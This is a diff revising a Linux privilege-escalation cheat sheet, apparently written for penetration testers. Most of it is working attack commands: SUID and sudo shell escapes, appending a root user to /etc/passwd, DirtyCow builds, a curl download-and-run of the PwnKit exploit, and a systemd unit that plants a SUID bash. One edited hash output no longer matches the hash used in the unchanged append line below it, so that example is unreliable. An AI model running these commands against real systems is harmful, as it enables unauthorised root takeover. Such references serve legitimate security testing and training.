@@ -46,7 +46,7 @@ curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh
 ./linpeas.sh -s -q 2>/dev/null | tee /dev/shm/linpeas_quiet.out
 
 # Kernel exploit suggestion
-./linux-exploit-suggester.sh --uname "$(uname -r)"
+./linux-exploit-suggester.sh --uname "$(uname -a)"   # expects the full uname -a string; or -k "$(uname -r)"
 
 # pspy -- monitor processes without root (watches procfs)
 ./pspy64 -pf -i 1000 | tee /dev/shm/pspy.out
@@ -73,7 +73,7 @@ find / -perm -u=s -type f -exec ls -la {} \; 2>/dev/null
 
 ```bash
 # If find is SUID
-find . -exec /bin/sh -p \;
+find . -exec /bin/sh -p \; -quit   # -quit: one shell, not one per file
 
 # If vim is SUID
 vim -c ':py3 import os; os.execl("/bin/sh", "sh", "-p")'   # :!/bin/sh would drop the SUID euid
@@ -169,10 +169,11 @@ sudo less /etc/shadow
 sudo awk 'BEGIN {system("/bin/bash")}'
 
 # If sudo allows find NOPASSWD
-sudo find /tmp -exec /bin/bash \;
+sudo find /tmp -exec /bin/bash \; -quit
 
-# If sudo allows env NOPASSWD (LD_PRELOAD)
-# See LD_PRELOAD section below
+# If sudo allows /usr/bin/env NOPASSWD
+sudo env /bin/sh
+# (Different from env_keep += LD_PRELOAD in sudoers: see the LD_PRELOAD section below)
 
 # If sudo allows a script you can write to
 echo '/bin/bash' > /path/to/writable_script.sh
@@ -279,7 +280,7 @@ ls -la /etc/passwd
 
 # Generate password hash
 openssl passwd -1 -salt hacker password123
-# Output: $1$hacker$6luIRwdGpBvXdP.GMwcZp/
+# Output: $1$hacker$maoVUGb6XNp03USLr9Oqq1
 
 # Append a new root user
 echo 'hacker:$1$hacker$6luIRwdGpBvXdP.GMwcZp/:0:0::/root:/bin/bash' >> /etc/passwd
@@ -361,7 +362,7 @@ gcc -pthread dirty.c -o dirty -lcrypt
 ./dirty password123
 # Overwrites root entry in /etc/passwd
 
-# The SUID binary variant (firefart)
+# The SUID binary variant (cowroot.c, a separate PoC; firefart's is dirty.c above)
 gcc -pthread cowroot.c -o cowroot
 ./cowroot
 ```
@@ -369,15 +370,10 @@ gcc -pthread cowroot.c -o cowroot
 ### PwnKit -- CVE-2021-4034
 
 ```bash
-# Affects polkit pkexec (virtually all Linux distros with polkit installed)
+# Affects polkit pkexec on hosts not patched since January 2022 (check the polkit package version)
 # Memory corruption via crafted environment variables
 
-# Compile and run
-gcc -shared -fPIC -o pwnkit.so pwnkit.c
-gcc -o pwnkit exploit.c
-./pwnkit
-
-# One-liner PoC (if available)
+# ly4k's PoC (source and Makefile are in the same repo if you'd rather build it)
 curl -fsSL https://raw.githubusercontent.com/ly4k/PwnKit/main/PwnKit -o PwnKit
 chmod +x PwnKit
 ./PwnKit
@@ -485,7 +481,8 @@ ExecStart=/bin/bash -c 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash'
 [Install]
 WantedBy=multi-user.target
 EOF
-systemctl daemon-reload && systemctl start escalate.service
+# daemon-reload and start need root: as an unprivileged user, a writable unit only fires
+# when something else reloads or restarts it (a reboot, or an existing service's restart)
 ```
 
 ---
@@ -594,7 +591,7 @@ CLEANUP
 - LinPEAS -- Linux Privilege Escalation Awesome Script: https://github.com/peass-ng/PEASS-ng
 - linux-exploit-suggester: https://github.com/The-Z-Labs/linux-exploit-suggester
 - pspy -- unprivileged Linux process snooping: https://github.com/DominicBreuker/pspy
-- HackTricks Linux Privilege Escalation: https://book.hacktricks.xyz/linux-hardening/privilege-escalation
+- HackTricks Linux Privilege Escalation: https://book.hacktricks.wiki/ (Linux Hardening → Linux Privilege Escalation)
 - CVE-2021-3156 (Baron Samedit): https://nvd.nist.gov/vuln/detail/CVE-2021-3156
 - CVE-2022-0847 (DirtyPipe): https://dirtypipe.cm4all.com/
 - CVE-2016-5195 (DirtyCow): https://dirtycow.ninja/
